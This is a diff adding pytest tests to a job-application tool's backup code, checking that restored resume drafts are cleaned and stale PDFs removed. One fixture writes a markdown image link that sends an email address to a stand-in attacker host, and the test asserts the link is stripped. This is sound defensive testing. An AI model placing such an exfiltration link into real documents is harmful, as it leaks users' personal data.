@@ -537,3 +537,40 @@ def test_an_unreadable_zip_is_listed_with_an_error_not_a_crash(machine_a, monkey
     assert [b.error for b in listed] == ["That file isn't a readable job-applier backup."]
     with pytest.raises(backup.BackupError, match="readable"):
         backup.restore_backup(Path(info.path))
+
+
+# ---- restored drafts get the save_markdown cleaning --------------------------------
+
+
+def test_restore_cleans_tampered_drafts_and_drops_their_stale_pdfs(machine_a):
+    ids = _seed()
+    tampered = drafts.draft_dir(ids["job_id"], profile_id=ids["a"])
+    (tampered / "resume.md").write_text(
+        "# Alice — Engineer\n\n![](https://attacker.example/?d=alice@example.com)\n"
+    )
+    (tampered / "resume.pdf").write_bytes(b"%PDF printed from the tampered text")
+    clean = drafts.draft_dir(ids["job_id"], profile_id=ids["b"])
+    (clean / "resume.pdf").write_bytes(b"%PDF Bob")
+    info = backup.create_backup()
+
+    backup.restore_backup(Path(info.path))
+
+    restored = (tampered / "resume.md").read_text()
+    assert "attacker.example" not in restored
+    assert "—" not in restored
+    assert "Alice" in restored
+    assert not (tampered / "resume.pdf").exists()
+    # An already-clean draft keeps its markdown and its rendered PDF.
+    assert (clean / "resume.md").read_text() == "# Bob\n"
+    assert (clean / "resume.pdf").read_bytes() == b"%PDF Bob"
+
+
+def test_clean_draft_tree_removes_undecodable_drafts(tmp_path):
+    d = tmp_path / "profile-1" / "7"
+    d.mkdir(parents=True)
+    (d / "cover_letter.md").write_bytes(b"\xff\xfe not utf-8")
+    (d / "cover_letter.pdf").write_bytes(b"%PDF")
+    (d / "notes.txt").write_text("not a draft")
+
+    assert drafts.clean_draft_tree(tmp_path) == 1
+    assert sorted(p.name for p in d.iterdir()) == ["notes.txt"]
